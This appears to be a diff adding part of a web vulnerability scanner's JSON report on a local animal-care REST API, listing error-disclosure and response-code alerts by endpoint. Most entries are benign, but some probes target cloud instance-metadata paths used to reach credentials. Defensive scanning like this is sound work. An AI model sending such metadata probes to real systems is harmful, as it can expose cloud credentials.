+							"uri": "http://localhost:8080/api/anexos/foto/",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos\/foto\/ ()(multipart:arquivo)",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "16855",
+							"uri": "http://localhost:8080/api/animais/10/",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/10\/ ()({id,nome,dataNascimento,sexo,especie,faseAnimal,porteAnimal,status,cor,peso,observacao,dataCadastro})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "665",
+							"uri": "http://localhost:8080/api/consultas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas\/10 ()(multipart:dados,arquivo)",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "16864",
+							"uri": "http://localhost:8080/api/consultas/10/",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas\/10\/ ()(multipart:dados,arquivo)",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "16868",
+							"uri": "http://localhost:8080/api/medicamentos/10/",
+							"nodeName": "http:\/\/localhost:8080\/api\/medicamentos\/10\/ ()({nome,dose,observacao,quantidadeEstoque,formaFarmaceutica,doseUnica,horarioInicial,intervaloHoras,dataInicial,dataFinal,animaisIds:[{}]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "16873",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/10/",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/10\/ ()({idAnimal,personalidade,dicaOng,socializacao:{pessoas:{status,descricao},criancas:{status,descricao},caes:{status,descricao},gatos:{status,descricao}},comportamentoGeral:{energia,vocalizacao,passeios},gostaDe:[],naoGostaDe:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "16874",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/animal/10/",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/animal\/10\/ ()({idAnimal,personalidade,dicaOng,socializacao:{pessoas:{status,descricao},criancas:{status,descricao},caes:{status,descricao},gatos:{status,descricao}},comportamentoGeral:{energia,vocalizacao,passeios},gostaDe:[],naoGostaDe:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "1032",
+							"uri": "http://localhost:8080/api/procedimentos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos\/10 ()(multipart:dados,arquivo)",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "16875",
+							"uri": "http://localhost:8080/api/procedimentos/10/",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos\/10\/ ()(multipart:dados,arquivo)",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "16882",
+							"uri": "http://localhost:8080/api/users/10/",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/ ()({name,email,password,active,permissions:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "16879",
+							"uri": "http://localhost:8080/api/users/10/fcm-token/",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token\/ ()(\"John Doe\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "16885",
+							"uri": "http://localhost:8080/api/vacinas/10/",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/10\/ ()({name,description,species,dosagem,local_aplicacao,data_aplicacao,data_inicial,data_proxima,ciclos,animaisIds:[{}]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						}
+					],
+					"count": "115",
+					"systemic": false,
+					"solution": "",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "388",
+					"wascid": "20",
+					"sourceid": "88"
+				},
+				{
+					"pluginid": "90022",
+					"alertRef": "90022",
+					"alert": "Application Error Disclosure",
+					"name": "Application Error Disclosure",
+					"riskcode": "1",
+					"confidence": "2",
+					"riskdesc": "Low (Medium)",
+					"desc": "<p>This page contains an error/warning message that may disclose sensitive information like the location of the file that produced the unhandled exception. This information can be used to launch further attacks against the web application. The alert could be a false positive if the error message is found inside a documentation page.</p>",
+					"instances":[ 
+						{
+							"id": "117",
+							"uri": "http://localhost:8080/api/anexos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "HTTP/1.1 500",
+							"otherinfo": ""
+						},
+						{
+							"id": "113",
+							"uri": "http://localhost:8080/api/anexos/10/download",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos\/10\/download",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "HTTP/1.1 500",
+							"otherinfo": ""
+						},
+						{
+							"id": "100",
+							"uri": "http://localhost:8080/api/anexos/upload?entidade=entidade&entidadeId=10",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos\/upload (entidade,entidadeId)(multipart:arquivo)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "HTTP/1.1 500",
+							"otherinfo": ""
+						},
+						{
+							"id": "95",
+							"uri": "http://localhost:8080/api/auth/forgot-password",
+							"nodeName": "http:\/\/localhost:8080\/api\/auth\/forgot-password ()({email})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "HTTP/1.1 500",
+							"otherinfo": ""
+						},
+						{
+							"id": "93",
+							"uri": "http://localhost:8080/api/auth/login",
+							"nodeName": "http:\/\/localhost:8080\/api\/auth\/login ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "HTTP/1.1 500",
+							"otherinfo": ""
+						},
+						{
+							"id": "51",
+							"uri": "http://localhost:8080/api/anexos/foto?entidade=entidade&entidadeId=10",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos\/foto (entidade,entidadeId)(multipart:arquivo)",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "HTTP/1.1 500",
+							"otherinfo": ""
+						}
+					],
+					"count": "6",
+					"systemic": false,
+					"solution": "<p>Review the source code of this page. Implement custom error pages. Consider implementing a mechanism to provide a unique error reference/identifier to the client (browser) while logging the details on the server side and not exposing them to the user.</p>",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "550",
+					"wascid": "13",
+					"sourceid": "88"
+				},
+				{
+					"pluginid": "10023",
+					"alertRef": "10023",
+					"alert": "Information Disclosure - Debug Error Messages",
+					"name": "Information Disclosure - Debug Error Messages",
+					"riskcode": "1",
+					"confidence": "2",
+					"riskdesc": "Low (Medium)",
+					"desc": "<p>The response appeared to contain common error messages returned by platforms such as ASP.NET, and Web-servers such as IIS and Apache. You can configure the list of common debug messages.</p>",
+					"instances":[ 
+						{
+							"id": "119",
+							"uri": "http://localhost:8080/api/anexos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "Internal Server Error",
+							"otherinfo": ""
+						},
+						{
+							"id": "114",
+							"uri": "http://localhost:8080/api/anexos/10/download",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos\/10\/download",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "Internal Server Error",
+							"otherinfo": ""
+						},
+						{
+							"id": "101",
+							"uri": "http://localhost:8080/api/anexos/upload?entidade=entidade&entidadeId=10",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos\/upload (entidade,entidadeId)(multipart:arquivo)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "Internal Server Error",
+							"otherinfo": ""
+						},
+						{
+							"id": "97",
+							"uri": "http://localhost:8080/api/auth/forgot-password",
+							"nodeName": "http:\/\/localhost:8080\/api\/auth\/forgot-password ()({email})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "Internal Server Error",
+							"otherinfo": ""
+						},
+						{
+							"id": "94",
+							"uri": "http://localhost:8080/api/auth/login",
+							"nodeName": "http:\/\/localhost:8080\/api\/auth\/login ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "Internal Server Error",
+							"otherinfo": ""
+						},
+						{
+							"id": "52",
+							"uri": "http://localhost:8080/api/anexos/foto?entidade=entidade&entidadeId=10",
+							"nodeName": "http:\/\/localhost:8080\/api\/anexos\/foto (entidade,entidadeId)(multipart:arquivo)",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "Internal Server Error",
+							"otherinfo": ""
+						}
+					],
+					"count": "6",
+					"systemic": false,
+					"solution": "<p>Disable debugging messages before pushing to production.</p>",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "1295",
+					"wascid": "13",
+					"sourceid": "88"
+				},
+				{
+					"pluginid": "100000",
+					"alertRef": "100000-1",
+					"alert": "A Client Error response code was returned by the server",
+					"name": "A Client Error response code was returned by the server",
+					"riskcode": "0",
+					"confidence": "3",
+					"riskdesc": "Informational (High)",
+					"desc": "<p>A response code of 401 was returned by the server.</p><p>This may indicate that the application is failing to handle unexpected input correctly.</p><p>Raised by the 'Alert on HTTP Response Code Error' script</p>",
+					"instances":[ 
+						{
+							"id": "23",
+							"uri": "http://localhost:8080/api/animais/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "21",
+							"uri": "http://localhost:8080/api/consultas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "18",
+							"uri": "http://localhost:8080/api/medicamentos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/medicamentos\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "13",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "10",
+							"uri": "http://localhost:8080/api/procedimentos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "6",
+							"uri": "http://localhost:8080/api/users/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "3",
+							"uri": "http://localhost:8080/api/vacinas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "12510",
+							"uri": "http://localhost:8080/computeMetadata/v1/",
+							"nodeName": "http:\/\/localhost:8080\/computeMetadata\/v1\/",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "12507",
+							"uri": "http://localhost:8080/latest/meta-data/",
+							"nodeName": "http:\/\/localhost:8080\/latest\/meta-data\/",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "12525",
+							"uri": "http://localhost:8080/metadata/instance",
+							"nodeName": "http:\/\/localhost:8080\/metadata\/instance",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "12527",
+							"uri": "http://localhost:8080/metadata/v1",
+							"nodeName": "http:\/\/localhost:8080\/metadata\/v1",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "12513",
+							"uri": "http://localhost:8080/opc/v1/instance/",
+							"nodeName": "http:\/\/localhost:8080\/opc\/v1\/instance\/",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "12517",
+							"uri": "http://localhost:8080/opc/v2/instance/",
+							"nodeName": "http:\/\/localhost:8080\/opc\/v2\/instance\/",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "12529",
+							"uri": "http://localhost:8080/openstack/latest/meta_data.json",
+							"nodeName": "http:\/\/localhost:8080\/openstack\/latest\/meta_data.json",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1545",
+							"uri": "http://localhost:8080",
+							"nodeName": "http:\/\/localhost:8080",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "16887",
+							"uri": "http://localhost:8080/",
+							"nodeName": "http:\/\/localhost:8080\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "70",
+							"uri": "http://localhost:8080/616447685346863535",
+							"nodeName": "http:\/\/localhost:8080\/616447685346863535",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "65",
+							"uri": "http://localhost:8080/api/animais",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "67",
+							"uri": "http://localhost:8080/api/animais/fases/CACHORRO",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/fases\/CACHORRO",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "66",
+							"uri": "http://localhost:8080/api/animais/validar-fase?especie=CACHORRO&fase=FILHOTE",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/validar-fase (especie,fase)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "64",
+							"uri": "http://localhost:8080/api/auth/me",
+							"nodeName": "http:\/\/localhost:8080\/api\/auth\/me",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "36",
+							"uri": "http://localhost:8080/api/consultas",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "19",
+							"uri": "http://localhost:8080/api/consultas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "77",
+							"uri": "http://localhost:8080/api/consultas/3877322848867449672",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas\/3877322848867449672",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "63",
+							"uri": "http://localhost:8080/api/consultas/animal/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas\/animal\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "78",
+							"uri": "http://localhost:8080/api/consultas/animal/5027278918300921740",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas\/animal\/5027278918300921740",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "62",
+							"uri": "http://localhost:8080/api/dashboard",
+							"nodeName": "http:\/\/localhost:8080\/api\/dashboard",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "32",
+							"uri": "http://localhost:8080/api/medicamentos",
+							"nodeName": "http:\/\/localhost:8080\/api\/medicamentos",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "16",
+							"uri": "http://localhost:8080/api/medicamentos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/medicamentos\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "79",
+							"uri": "http://localhost:8080/api/medicamentos/1855244031232201382",
+							"nodeName": "http:\/\/localhost:8080\/api\/medicamentos\/1855244031232201382",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "11",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "81",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/8123281228114686624",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/8123281228114686624",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "14",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/animal/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/animal\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "61",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/animal/10/qrcode?baseUrl=baseUrl",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/animal\/10\/qrcode (baseUrl)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "82",
+							"uri": "http://localhost:8080/api/perfis-comportamentais/animal/8075952408296084461",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais\/animal\/8075952408296084461",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "59",
+							"uri": "http://localhost:8080/api/permissions",
+							"nodeName": "http:\/\/localhost:8080\/api\/permissions",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "84",
+							"uri": "http://localhost:8080/api/permissions/1098827195810846789",
+							"nodeName": "http:\/\/localhost:8080\/api\/permissions\/1098827195810846789",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "60",
+							"uri": "http://localhost:8080/api/permissions/ZAP",
+							"nodeName": "http:\/\/localhost:8080\/api\/permissions\/ZAP",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "29",
+							"uri": "http://localhost:8080/api/procedimentos",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "8",
+							"uri": "http://localhost:8080/api/procedimentos/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "85",
+							"uri": "http://localhost:8080/api/procedimentos/7143688597269202716",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos\/7143688597269202716",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "58",
+							"uri": "http://localhost:8080/api/procedimentos/animal/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos\/animal\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "86",
+							"uri": "http://localhost:8080/api/procedimentos/animal/1734288902425675816",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos\/animal\/1734288902425675816",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "27",
+							"uri": "http://localhost:8080/api/users",
+							"nodeName": "http:\/\/localhost:8080\/api\/users",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "4",
+							"uri": "http://localhost:8080/api/users/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "88",
+							"uri": "http://localhost:8080/api/users/6277926972021765432",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/6277926972021765432",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "25",
+							"uri": "http://localhost:8080/api/vacinas",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "1",
+							"uri": "http://localhost:8080/api/vacinas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "91",
+							"uri": "http://localhost:8080/api/vacinas/2746965394510241031",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/2746965394510241031",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "57",
+							"uri": "http://localhost:8080/api/vacinas/animal/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/animal\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "92",
+							"uri": "http://localhost:8080/api/vacinas/animal/4430149346113930488",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/animal\/4430149346113930488",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "116",
+							"uri": "http://localhost:8080/api/animais/calcular-idade",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/calcular-idade ()({id,nome,dataNascimento,sexo,especie,faseAnimal,porteAnimal,status,cor,peso,observacao,dataCadastro})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "319",
+							"uri": "http://localhost:8080/api/animais/criarAnimal",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/criarAnimal ()({id,nome,dataNascimento,sexo,especie,faseAnimal,porteAnimal,status,cor,peso,observacao,dataCadastro})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "55",
+							"uri": "http://localhost:8080/api/animais/criarAnimal",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/criarAnimal ()({id,nome,dataNascimento,sexo,especie,faseAnimal,porteAnimal,status,cor,peso,observacao,dataCadastro})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "50",
+							"uri": "http://localhost:8080/api/auth/refresh",
+							"nodeName": "http:\/\/localhost:8080\/api\/auth\/refresh",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "49",
+							"uri": "http://localhost:8080/api/auth/reset-password",
+							"nodeName": "http:\/\/localhost:8080\/api\/auth\/reset-password ()({token,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "44",
+							"uri": "http://localhost:8080/api/auth/setup-password",
+							"nodeName": "http:\/\/localhost:8080\/api\/auth\/setup-password ()({token,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "39",
+							"uri": "http://localhost:8080/api/consultas",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas ()(multipart:dados,arquivo)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "882",
+							"uri": "http://localhost:8080/api/medicamentos",
+							"nodeName": "http:\/\/localhost:8080\/api\/medicamentos ()({nome,dose,observacao,quantidadeEstoque,formaFarmaceutica,doseUnica,horarioInicial,intervaloHoras,dataInicial,dataFinal,animaisIds:[]})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "34",
+							"uri": "http://localhost:8080/api/medicamentos",
+							"nodeName": "http:\/\/localhost:8080\/api\/medicamentos ()({nome,dose,observacao,quantidadeEstoque,formaFarmaceutica,doseUnica,horarioInicial,intervaloHoras,dataInicial,dataFinal,animaisIds:[{}]})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "875",
+							"uri": "http://localhost:8080/api/perfis-comportamentais",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais ()({idAnimal,personalidade,dicaOng,socializacao:{pessoas:{status,descricao},criancas:{status,descricao},caes:{status,descricao},gatos:{status,descricao}},comportamentoGeral:{energia,vocalizacao,passeios},gostaDe:[],naoGostaDe:[]})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "31",
+							"uri": "http://localhost:8080/api/perfis-comportamentais",
+							"nodeName": "http:\/\/localhost:8080\/api\/perfis-comportamentais ()({idAnimal,personalidade,dicaOng,socializacao:{pessoas:{status,descricao},criancas:{status,descricao},caes:{status,descricao},gatos:{status,descricao}},comportamentoGeral:{energia,vocalizacao,passeios},gostaDe:[],naoGostaDe:[]})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "30",
+							"uri": "http://localhost:8080/api/procedimentos",
+							"nodeName": "http:\/\/localhost:8080\/api\/procedimentos ()(multipart:dados,arquivo)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "28",
+							"uri": "http://localhost:8080/api/users",
+							"nodeName": "http:\/\/localhost:8080\/api\/users ()({name,email,permissions:[]})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "1754",
+							"uri": "http://localhost:8080/api/vacinas",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas ()({name,description,species,dosagem,local_aplicacao,data_aplicacao,data_inicial,data_proxima,ciclos,animaisIds:[]})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1616",
+							"uri": "http://localhost:8080/api/vacinas",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas ()({name,description,species,dosagem,local_aplicacao,data_aplicacao,data_inicial,data_proxima,ciclos,animaisIds:[{}]})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "26",
+							"uri": "http://localhost:8080/api/vacinas",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas ()({name,description,species,dosagem,local_aplicacao,data_aplicacao,data_inicial,data_proxima,ciclos,animaisIds:[{}]})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "104",
+							"uri": "http://localhost:8080/api/animais/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/10 ()({id,nome,dataNascimento,sexo,especie,faseAnimal,porteAnimal,status,cor,peso,observacao,dataCadastro})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "22",
+							"uri": "http://localhost:8080/api/animais/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/animais\/10 ()({id,nome,dataNascimento,sexo,especie,faseAnimal,porteAnimal,status,cor,peso,observacao,dataCadastro})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "20",
+							"uri": "http://localhost:8080/api/consultas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/consultas\/10 ()(multipart:dados,arquivo)",
+							"method": "PUT",
